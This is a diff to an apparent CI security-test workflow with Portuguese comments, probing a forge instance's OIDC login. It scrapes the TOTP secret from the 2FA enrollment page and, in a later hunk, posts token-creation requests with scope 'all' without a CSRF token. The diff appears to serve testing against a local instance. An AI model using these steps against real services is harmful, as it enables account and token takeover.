@@ -243,9 +243,13 @@ jobs:
           login jt 8011 '{"nickname":"tid-8011","email":"tid-8011@bridge.invalid","email_verified":true}'
           c=$(curl -sS -b jt -c jt -o "$RUNNER_TEMP/enr.html" -w '%{http_code}' $BASE/user/settings/security/two_factor/enroll); echo "GET .../two_factor/enroll -> HTTP $c"
           CSRF=$(get_csrf "$RUNNER_TEMP/enr.html"); echo "csrf obtido: $([ -n "$CSRF" ] && echo sim || echo NAO)"
-          SECRET=$(sed 's/<[^>]*>/ /g' "$RUNNER_TEMP/enr.html" | grep -oE '[A-Z2-7]{16,64}' | head -1)
-          echo "segredo base32 achado na pagina: $([ -n "$SECRET" ] && echo "sim (${#SECRET} chars)" || echo NAO)"
-          if [ -n "$SECRET" ] && [ -n "$CSRF" ]; then
+          # rodada 3: candidatos em LINHA propria (uma linha = um texto), para nao juntar texto vizinho; so comprimentos sao impressos
+          sed 's/<[^>]*>/\n/g' "$RUNNER_TEMP/enr.html" | tr -d ' \t\r' | grep -E '^[A-Z2-7]{16,64}$' > "$RUNNER_TEMP/cands.txt"
+          echo "candidatos base32 (so comprimentos): $(awk '{printf "%d ", length($0)}' "$RUNNER_TEMP/cands.txt")"
+          SECRET=$(awk 'length($0)==32{print; exit}' "$RUNNER_TEMP/cands.txt"); [ -z "$SECRET" ] && SECRET=$(head -1 "$RUNNER_TEMP/cands.txt")
+          echo "segredo base32 usado: $([ -n "$SECRET" ] && echo "sim (${#SECRET} chars)" || echo NAO)"
+          echo "formulario de enroll: $(grep -oE '<form[^>]*enroll[^>]*>' "$RUNNER_TEMP/enr.html" | head -2 | cut -c1-140)"; echo "campos: $(grep -oE '<input[^>]*name="[^"]+"' "$RUNNER_TEMP/enr.html" | grep -oE 'name="[^"]+"' | sort -u | tr '\n' ' ')"
+          if [ -n "$SECRET" ]; then
             CODE=$(S="$SECRET" python3 -I -c "
           import os,base64,hmac,hashlib,struct,time
           s=os.environ['S']; s+='='*(-len(s)%8)
@@ -288,13 +292,14 @@ jobs:
           echo "--- trechos sobre token/scope"; sed 's/<[^>]*>/ /g' "$RUNNER_TEMP/app2.html" | tr -s ' \n' | grep -iE 'generate|token|scope' | head -6
           CSRF=$(get_csrf "$RUNNER_TEMP/app2.html"); echo "csrf obtido: $([ -n "$CSRF" ] && echo sim || echo NAO)"; [ -z "$CSRF" ] && csrf_names "$RUNNER_TEMP/app2.html"
           SC=$(grep -oE 'name="scope"[^>]*value="[^"]+"' "$RUNNER_TEMP/app2.html" | head -1 | sed 's/.*value="//; s/"$//'); echo "valor de scope achado: ${SC:-nenhum}"
-          if [ -n "$CSRF" ]; then
+          # rodada 3: sem a trava do csrf (o R1 mostrou que o POST de conta funciona sem o campo)
+          for path in /user/settings/applications /user/settings/applications/tokens/new; do
             pc=$(curl -sS -b jk -c jk -o "$RUNNER_TEMP/tok2.html" -w '%{http_code}' -X POST --data-urlencode "_csrf=$CSRF" \
-              --data-urlencode "name=tok-r4" --data-urlencode "scope=${SC:-all}" $BASE/user/settings/applications)
-            echo "POST /user/settings/applications (so a sessao OIDC) -> HTTP $pc"
-            sed 's/<[^>]*>//g' "$RUNNER_TEMP/tok2.html" | grep -iE 'token|error|password|senha' | tr -s ' \n' | head -3
+              --data-urlencode "name=tok-r4" --data-urlencode "scope=${SC:-all}" "$BASE$path")
+            echo "POST $path (so a sessao OIDC) -> HTTP $pc"
+            sed 's/<[^>]*>//g' "$RUNNER_TEMP/tok2.html" | grep -iE 'token|error|password|senha|not found' | tr -s ' \n' | head -3
             echo "token 'tok-r4' listado depois? $(curl -sS -b jk $BASE/user/settings/applications | grep -c 'tok-r4')"
-          fi
+          done
           warns
 
       - name: "9 logs do forge (ultima instancia)"
